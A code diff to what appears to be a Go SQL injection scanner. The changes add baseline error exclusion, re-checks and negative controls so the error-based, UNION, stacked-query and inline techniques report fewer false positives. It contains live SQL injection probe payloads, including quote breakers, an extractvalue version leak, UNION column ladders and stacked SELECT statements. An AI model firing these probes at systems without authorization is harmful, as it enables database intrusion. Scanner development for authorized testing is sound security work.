@@ -83,6 +83,14 @@ type Engine struct {
 	// without cgo) the engine must say so rather than report a clean scan
 	probeErr error
 
+	// Per-parameter evidence caches, shared by every technique so the canary and
+	// the indifference probe are each spent once per parameter, not once per
+	// technique. Guarded by the same mutex as findings: techniques run in
+	// parallel goroutines.
+	reflectKnown  map[string]bool
+	ignoresKnown  map[string]bool
+	baselineKnown map[string]map[string]bool
+
 	// dialect + payload grammar (populated lazily once the DBMS is known)
 	dbms     string
 	dbmsOnce sync.Once
@@ -91,7 +99,9 @@ type Engine struct {
 }
 
 func New(l *logx.Logger, h *httpx.Client, o *cli.Options) *Engine {
-	e := &Engine{Log: l, HTTP: h, Opts: o}
+	e := &Engine{Log: l, HTTP: h, Opts: o,
+		reflectKnown: map[string]bool{}, ignoresKnown: map[string]bool{},
+		baselineKnown: map[string]map[string]bool{}}
 	// A bad --regexp is a usage error; the caller reports it. New keeps its
 	// signature by falling back to structural comparison and logging loudly.
 	if m, err := BuildMatcher(o); err != nil {
@@ -523,9 +533,21 @@ var errorSignatures = []errSig{
 }
 
 func (e *Engine) errorBased(ctx context.Context, t *target.Target, p target.Point) {
+	// A page that *already* shows a database error (documentation, a log viewer,
+	// a help page quoting ORA-00933) is not evidence of anything we did. Record
+	// which signatures the untouched page already matches, and require the probe
+	// to produce a signature the baseline did not have.
+	banned := e.baselineSignatures(ctx, t, p)
+
 	probes := []string{p.Value + "'", p.Value + "\"", p.Value + "'\")", p.Value + "\\"}
 	if e.Opts.Risk >= 2 {
 		probes = append(probes, p.Value+"' AND extractvalue(1,concat(0x7e,version()))-- -")
+	}
+
+	var promising []struct {
+		payload string
+		sig     errSig
+		body    []byte
 	}
 	for _, pr := range probes {
 		v := e.payload(pr)
@@ -534,17 +556,85 @@ func (e *Engine) errorBased(ctx context.Context, t *target.Target, p target.Poin
 			continue
 		}
 		for _, sig := range errorSignatures {
-			if loc := sig.re.FindIndex(r.Body); loc != nil {
-				snippet := string(r.Body[max(0, loc[0]-40):min(len(r.Body), loc[1]+40)])
-				e.add(Finding{
-					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "error-based",
-					Confidence: 92, Payload: v, DBMS: sig.dbms,
-					Evidence: strings.TrimSpace(snippet), Tamper: e.Chain,
-				})
-				return
+			if banned[sig.dbms+"|"+sig.re.String()] {
+				continue // this error was already on the page before we touched it
+			}
+			if sig.re.Match(r.Body) {
+				promising = append(promising, struct {
+					payload string
+					sig     errSig
+					body    []byte
+				}{v, sig, r.Body})
+				break
 			}
 		}
 	}
+	if len(promising) == 0 {
+		return
+	}
+
+	// Corroboration: the same signature must appear from at least two different
+	// failing payload shapes, or from one shape plus a second, different
+	// signature. One regex hit on one request is how a static page with a
+	// quoted error string was reported as Oracle SQLi.
+	best := promising[0]
+	if len(promising) == 1 {
+		// Re-fire the same probe once: a cache or a random advert can produce a
+		// one-off match.
+		r := e.fire(ctx, t, p, best.payload)
+		if r.Err != nil || !best.sig.re.Match(r.Body) {
+			e.describeRejection("error-based", p.Name,
+				fmt.Sprintf("the %s signature did not reproduce on a second request", best.sig.dbms))
+			return
+		}
+	}
+	loc := best.sig.re.FindIndex(best.body)
+	snippet := ""
+	if loc != nil {
+		snippet = string(best.body[max(0, loc[0]-40):min(len(best.body), loc[1]+40)])
+	}
+	e.add(Finding{
+		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "error-based",
+		Confidence: 92, Payload: best.payload, DBMS: best.sig.dbms,
+		Evidence: strings.TrimSpace(snippet), Tamper: e.Chain,
+	})
+}
+
+// baselineSignatures returns the DBMS error signatures the untouched page
+// already matches. Those cannot be evidence that our payload caused anything.
+func (e *Engine) baselineSignatures(ctx context.Context, t *target.Target, p target.Point) map[string]bool {
+	out := map[string]bool{}
+	if e.baselineKnown == nil {
+		return out
+	}
+	if cached, ok := e.baselineKnown[reflectKey(t, p)]; ok {
+		return cached
+	}
+	// The untouched value, plus an obviously benign extra one: a page that
+	// shows an error for both is showing stored text, not our doing.
+	var bodies []string
+	for _, v := range []string{p.Value, p.Value + "1"} {
+		if r := e.fire(ctx, t, p, v); r != nil && r.Err == nil {
+			bodies = append(bodies, string(r.Body))
+		}
+	}
+	for _, sig := range errorSignatures {
+		matched := false
+		for _, b := range bodies {
+			if sig.re.MatchString(b) {
+				matched = true
+				break
+			}
+		}
+		if matched {
+			out[sig.dbms+"|"+sig.re.String()] = true
+		}
+	}
+	if len(out) > 0 {
+		e.Log.Infof("the baseline of %q already contains database error text; those signatures are excluded for this parameter", p.Name)
+	}
+	e.baselineKnown[reflectKey(t, p)] = out
+	return out
 }
 
 // ---------------------------------------------------------------- union
@@ -556,7 +646,7 @@ func (e *Engine) union(ctx context.Context, t *target.Target, p target.Point) {
 		e.Log.Debugf("union align: %v", err)
 		return
 	}
-	cols := 0
+	cols, broke := 0, false
 	for _, clause := range ladder {
 		v := e.payload(fmt.Sprintf("%s' %s-- -", p.Value, clause))
 		r := e.fire(ctx, t, p, v)
@@ -564,33 +654,70 @@ func (e *Engine) union(ctx context.Context, t *target.Target, p target.Point) {
 			return
 		}
 		if r.Status >= 500 || hasSQLError(r.Body) {
+			// The clause stopped being accepted: that transition is the
+			// measurement, and it is what makes `cols` meaningful.
+			broke = true
 			break
 		}
-		// ORDER BY n executed fine, so column n exists.
 		cols++
 	}
-	if cols < 1 {
+	// A ladder that reaches the ceiling without ever breaking measured nothing:
+	// 3.2.2 reported "14 columns" (the ceiling at --level=2) on exactly this.
+	if !plausibleColumnCount(cols, maxCols, broke) {
+		e.describeRejection("UNION", p.Name,
+			fmt.Sprintf("ORDER BY never stopped before the ceiling (%d clauses accepted, no boundary)", cols))
 		return
 	}
+
 	// Confirm alignment with a marker in every candidate position: the real
-	// column count is the one that reflects the token back.
+	// column count is the one that reflects the token back. The marker is a
+	// multi-part canary so that a value simply echoed in the page cannot
+	// reproduce it by accident.
 	for idx := 0; idx < cols; idx++ {
-		token := randToken()
+		token := canaryToken()
 		v := e.payload(payload.Union(p.Value, cols, idx, token))
 		r := e.fire(ctx, t, p, v)
 		if r.Err != nil || hasSQLError(r.Body) {
 			continue
 		}
-		if strings.Contains(string(r.Body), token) {
-			e.add(Finding{
-				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
-				Confidence: 95, Payload: v,
-				Evidence: fmt.Sprintf("%d columns, marker in column %d", cols, idx+1),
-				Tamper:   e.Chain,
-			})
-			return
+		arityOK := e.negativeArityControl(ctx, t, p, cols)
+		ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, arityOK)
+		if !ok {
+			if !arityOK {
+				why = fmt.Sprintf("%d columns accepted but %d columns also accepted (no arity discrimination)", cols, cols+1)
+			}
+			e.describeRejection("UNION", p.Name, why)
+			continue
 		}
+		e.add(Finding{
+			URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
+			Confidence: 95, Payload: v,
+			Evidence: fmt.Sprintf("%d columns, marker in column %d, %d columns rejected", cols, idx+1, cols+1),
+			Tamper:   e.Chain,
+		})
+		return
 	}
+}
+
+// negativeArityControl asks one more question before a UNION is believed: a
+// UNION with one column too many must be *rejected*. A target that accepts both
+// is not evaluating the column list, so the count it "confirmed" is fiction.
+func (e *Engine) negativeArityControl(ctx context.Context, t *target.Target, p target.Point, cols int) bool {
+	token := canaryToken()
+	v := e.payload(payload.Union(p.Value, cols+1, 0, token))
+	r := e.fire(ctx, t, p, v)
+	if r.Err != nil {
+		// Transport failure tells us nothing either way; do not manufacture
+		// confidence from it.
+		return false
+	}
+	if r.Status >= 500 || hasSQLError(r.Body) {
+		return true
+	}
+	// The overshoot was accepted without complaint. It is only acceptable if the
+	// marker did *not* come back where ours would be — otherwise the target is
+	// echoing, which markerProvesExecution already rejects.
+	return !strings.Contains(string(r.Body), token)
 }
 
 // stacked runs stacked-query probes (risk >= 2: they execute extra statements).
@@ -601,20 +728,27 @@ func (e *Engine) stacked(ctx context.Context, t *target.Target, p target.Point) 
 	// "No error" is not proof: a page that ignores the payload entirely also
 	// returns 200. Make the second statement produce something observable, and
 	// only report when that exact marker comes back.
-	token := randToken()
+	token := canaryToken()
 	raw := fmt.Sprintf("%s'; SELECT '%s'%s", p.Value, token, commentFor(e.DBMS()))
 	v := e.payload(raw)
 	r := e.fire(ctx, t, p, v)
 	if r.Err != nil || r.Status >= 500 {
 		return
 	}
-	if strings.Contains(string(r.Body), token) {
+	// Negative control: the same marker behind a first statement that cannot
+	// execute. If it still comes back, the marker is a reflection, not a result.
+	neg := e.payload(fmt.Sprintf("%s'); BROKEN(%s)%s", p.Value, token, commentFor(e.DBMS())))
+	rn := e.fire(ctx, t, p, neg)
+	negOK := rn == nil || rn.Err != nil || !strings.Contains(string(rn.Body), token)
+	if ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, negOK); ok {
 		e.add(Finding{
 			URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "stacked queries",
 			Confidence: 85, Payload: v,
 			Evidence: "second statement executed and its result was rendered",
 			Tamper:   e.Chain,
 		})
+	} else {
+		e.describeRejection("stacked queries", p.Name, why)
 	}
 }
 
@@ -627,7 +761,7 @@ func (e *Engine) inline(ctx context.Context, t *target.Target, p target.Point) {
 	}
 	for _, pl := range set.For("inline", p.Value, 3) {
 		for _, idx := range []int{0, 2} {
-			token := randToken()
+			token := canaryToken()
 			base := strings.ReplaceAll(pl.SQL, "NULL,NULL,NULL", strings.Join(
 				[]string{"NULL", "NULL", "'" + token + "'"}, ","))
 			_ = idx
@@ -636,13 +770,21 @@ func (e *Engine) inline(ctx context.Context, t *target.Target, p target.Point) {
 			if r.Err != nil || r.Status >= 500 {
 				continue
 			}
-			if strings.Contains(string(r.Body), token) {
+			// Negative control: the same marker with the comment marker removed,
+			// so the obfuscation cannot be what carries it back.
+			plain := strings.ReplaceAll(base, "/*!", "/*")
+			neg := e.payload(plain)
+			rn := e.fire(ctx, t, p, neg)
+			negOK := rn == nil || rn.Err != nil || !strings.Contains(string(rn.Body), token)
+			if ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, negOK); ok {
 				e.add(Finding{
 					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "inline query",
 					Confidence: 88, Payload: v, Evidence: "marker reflected through inline comment syntax",
 					Tamper: e.Chain,
 				})
 				return
+			} else {
+				e.describeRejection("inline query", p.Name, why)
 			}
 		}
 	}
